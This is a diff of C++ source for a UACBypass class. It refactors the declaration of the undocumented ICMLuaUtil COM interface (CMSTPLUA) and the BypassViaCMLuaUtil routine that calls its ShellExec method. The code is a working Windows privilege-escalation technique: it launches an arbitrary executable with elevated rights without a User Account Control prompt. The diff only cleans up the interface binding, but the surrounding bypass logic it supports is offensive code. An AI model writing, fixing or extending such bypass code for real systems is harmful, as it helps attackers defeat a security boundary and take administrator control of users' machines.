@@ -21,30 +21,24 @@ static const CLSID CLSID_CMSTPLUA = {
     0x3E5FC7F9, 0x9A51, 0x4367, { 0x90, 0x63, 0xA1, 0x20, 0x24, 0x4F, 0xBE, 0xC7 }
 };
 
-struct ICMLuaUtilVtbl;
-
-struct ICMLuaUtil {
-    struct ICMLuaUtilVtbl* lpVtbl;
-};
-
-struct ICMLuaUtilVtbl {
-    HRESULT(STDMETHODCALLTYPE* QueryInterface)(ICMLuaUtil* This, REFIID riid, void** ppvObject);
-    ULONG(STDMETHODCALLTYPE* AddRef)(ICMLuaUtil* This);
-    ULONG(STDMETHODCALLTYPE* Release)(ICMLuaUtil* This);
-    HRESULT(STDMETHODCALLTYPE* Method1)(ICMLuaUtil* This);
-    HRESULT(STDMETHODCALLTYPE* Method2)(ICMLuaUtil* This);
-    HRESULT(STDMETHODCALLTYPE* Method3)(ICMLuaUtil* This);
-    HRESULT(STDMETHODCALLTYPE* Method4)(ICMLuaUtil* This);
-    HRESULT(STDMETHODCALLTYPE* Method5)(ICMLuaUtil* This);
-    HRESULT(STDMETHODCALLTYPE* Method6)(ICMLuaUtil* This);
-    HRESULT(STDMETHODCALLTYPE* ShellExec)(
-        ICMLuaUtil* This,
+MIDL_INTERFACE("6EDD6D74-C007-4E75-B76A-E5740995E24C")
+ICMLuaUtil : public IUnknown
+{
+public:
+    virtual HRESULT STDMETHODCALLTYPE SetRegistryStringValue(HKEY hKey, LPCWSTR lpSubKey, LPCWSTR lpValueName, LPCWSTR lpData) = 0;
+    virtual HRESULT STDMETHODCALLTYPE GetRegistryStringValue(HKEY hKey, LPCWSTR lpSubKey, LPCWSTR lpValueName, LPWSTR* lpData) = 0;
+    virtual HRESULT STDMETHODCALLTYPE DeleteRegistryStringValue(HKEY hKey, LPCWSTR lpSubKey, LPCWSTR lpValueName) = 0;
+    virtual HRESULT STDMETHODCALLTYPE DeleteRegistryKey(HKEY hKey, LPCWSTR lpSubKey) = 0;
+    virtual HRESULT STDMETHODCALLTYPE LaunchInfSection(LPCWSTR lpInfFile, LPCWSTR lpSectionName, DWORD dwFlags) = 0;
+    virtual HRESULT STDMETHODCALLTYPE LaunchInfSectionEx(LPCWSTR lpInfFile, LPCWSTR lpSectionName, DWORD dwFlags) = 0;
+    virtual HRESULT STDMETHODCALLTYPE CreateShortcut(LPCWSTR lpShortcutPath, LPCWSTR lpTarget, LPCWSTR lpArguments, LPCWSTR lpDescription, LPCWSTR lpIconPath, int iIconIndex, int nShowCmd) = 0;
+    virtual HRESULT STDMETHODCALLTYPE ShellExec(
         LPCWSTR lpFile,
         LPCWSTR lpParameters,
         LPCWSTR lpDirectory,
         ULONG fMask,
         ULONG nShow
-    );
+    ) = 0;
 };
 
 bool UACBypass::IsElevated() {
@@ -83,8 +77,7 @@ bool UACBypass::BypassViaCMLuaUtil(const std::wstring& exePath, const std::wstri
 
     bool success = false;
     if (SUCCEEDED(hr) && pCMLuaUtil) {
-        hr = pCMLuaUtil->lpVtbl->ShellExec(
-            pCMLuaUtil,
+        hr = pCMLuaUtil->ShellExec(
             exePath.c_str(),
             arguments.empty() ? nullptr : arguments.c_str(),
             nullptr,
@@ -94,7 +87,7 @@ bool UACBypass::BypassViaCMLuaUtil(const std::wstring& exePath, const std::wstri
         if (SUCCEEDED(hr)) {
             success = true;
         }
-        pCMLuaUtil->lpVtbl->Release(pCMLuaUtil);
+        pCMLuaUtil->Release();
     }
 
     if (coInit) {
